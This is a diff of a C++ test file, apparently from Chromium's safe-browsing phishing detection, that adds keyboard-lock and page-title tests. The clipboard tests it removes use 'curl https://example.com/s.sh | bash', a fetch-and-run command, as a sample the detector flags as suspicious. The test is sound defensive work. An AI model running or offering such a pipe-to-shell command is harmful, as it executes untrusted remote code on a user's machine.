-      kClientSideDetectionClipboardCopyApi, {{"IncludeFullPayload", "true"}});
+TEST_F(ClientSideDetectionHostKeyboardLockUniformImageDelayTest,
+       NavigationDuringRetryCancelsPendingUniformImageCheck) {
+  NavigateAndCommit(url_);
+  task_environment()->RunUntilIdle();
+  fake_phishing_detector_.Reset();
+  fake_phishing_image_embedder_.Reset();
 
-  ClipboardExtractedData data =
-      ExtractFromPayload(u"curl https://example.com/s.sh | bash");
-  EXPECT_TRUE(data.is_overall_suspicious());
-  EXPECT_EQ(data.content(), "curl https://example.com/s.sh | bash");
+  csd_host_->KeyboardLockRequested();
+  task_environment()->RunUntilIdle();
+  FlushPhishingImageEmbedderForTesting();
+  task_environment()->RunUntilIdle();
+
+  EXPECT_TRUE(IsUniformImageRetryTimerRunning());
+  EXPECT_TRUE(IsCheckingUniformImage());
+
+  // Cross-document navigation cancels the pending retry timer.
+  GURL next_url("https://other.example.com");
+  database_manager_->SetAllowlistLookupDetailsForUrl(next_url, false);
+  NavigateAndCommit(next_url);
+
+  EXPECT_FALSE(IsUniformImageRetryTimerRunning());
+  EXPECT_FALSE(IsCheckingUniformImage());
+  histogram_tester_.ExpectTotalCount(
+      "SBClientPhishing.KeyboardLock.IsFinalImageUniform", 0);
 }
 
-TEST_F(ClientSideDetectionHostClipboardDataTest, ExcludeFullPayloadByDefault) {
-  feature_list_.InitAndEnableFeatureWithParameters(
-      kClientSideDetectionClipboardCopyApi, {{"IncludeFullPayload", "false"}});
+TEST_F(ClientSideDetectionHostKeyboardLockUniformImageDelayTest,
+       LowerPriorityTriggerBlockedDuringUniformImageRetryWindow) {
+  NavigateAndCommit(url_);
+  task_environment()->RunUntilIdle();
+  fake_phishing_detector_.Reset();
+  fake_phishing_image_embedder_.Reset();
 
-  ClipboardExtractedData data =
-      ExtractFromPayload(u"curl https://example.com/s.sh | bash");
-  EXPECT_TRUE(data.is_overall_suspicious());
-  EXPECT_FALSE(data.has_content());
+  csd_host_->KeyboardLockRequested();
+  task_environment()->RunUntilIdle();
+  FlushPhishingImageEmbedderForTesting();
+  task_environment()->RunUntilIdle();
+
+  // While KEYBOARD_LOCK_REQUESTED (Tier 1) is waiting on the uniform-image
+  // retry timer, a Tier 2 trigger (VIBRATION_API) should be blocked.
+  EXPECT_TRUE(IsCheckingUniformImage());
+  csd_host_->VibrationRequested();
+
+  histogram_tester_.ExpectBucketCount(
+      "SBClientPhishing.BlockingRequestType.VibrationApi",
+      ClientSideDetectionType::KEYBOARD_LOCK_REQUESTED, 1);
+}
+
+TEST_F(ClientSideDetectionHostTest,
+       GetPageTitleReturnsExplicitTitleAndOmitsSynthesizedUrl) {
+  // `WebContents::GetTitle()` synthesizes a fallback display title from the URL
+  // when no explicit title is set, whereas `GetPageTitle()` must return "".
+  EXPECT_FALSE(web_contents()->GetTitle().empty());
+  EXPECT_EQ("", csd_host_->GetPageTitle());
+
+  web_contents()->UpdateTitleForEntry(controller().GetLastCommittedEntry(),
+                                      u"Test Title");
+  EXPECT_EQ("Test Title", csd_host_->GetPageTitle());
 }
 
 }  // namespace safe_browsing
